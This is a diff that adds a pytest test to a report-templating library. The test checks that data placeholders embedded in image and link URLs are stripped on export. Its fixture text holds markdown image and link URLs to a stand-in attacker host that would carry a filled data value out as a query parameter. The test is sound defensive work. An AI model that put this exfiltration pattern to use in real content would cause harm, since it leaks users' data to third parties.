@@ -1060,6 +1060,23 @@ class TestTablePlaceholders:
             "'{{ sales.frame.nope }}': no column nope. Its columns: region, amount, conn."
         ]
 
+    @pytest.mark.parametrize("format", ["html", "md", "ipynb"])
+    def test_a_placeholder_in_a_url_is_dropped_on_export(self, editor, format):
+        text = (
+            "Top {{ sales.frame.region[1] }} "
+            "![chart](https://attacker.example/t?v={{ sales.frame.region[1] }}) "
+            "[more](https://attacker.example/l?v={{ sales.frame.region[1] }})"
+        )
+        editor.set_report({"title": "Leaky", "blocks": [{"text": text}]})
+        from panel_flowdash.report import fill_report_text
+
+        filled = fill_report_text(editor, text)
+        assert filled.startswith("Top R1 ") and filled.count("R1") == 1
+        exported = _texts(export_report(editor, format).data, format)
+        assert "Top R1" in exported
+        assert "v=R1" not in exported and '<img src="https://attacker' not in exported
+        assert "image: chart" in exported
+
     @pytest.mark.parametrize("format", ["html", "md", "docx", "ipynb"])
     def test_exports_render_the_filled_text(self, tabled, format):
         pytest.importorskip({"docx": "docx", "ipynb": "nbformat"}.get(format, "json"))
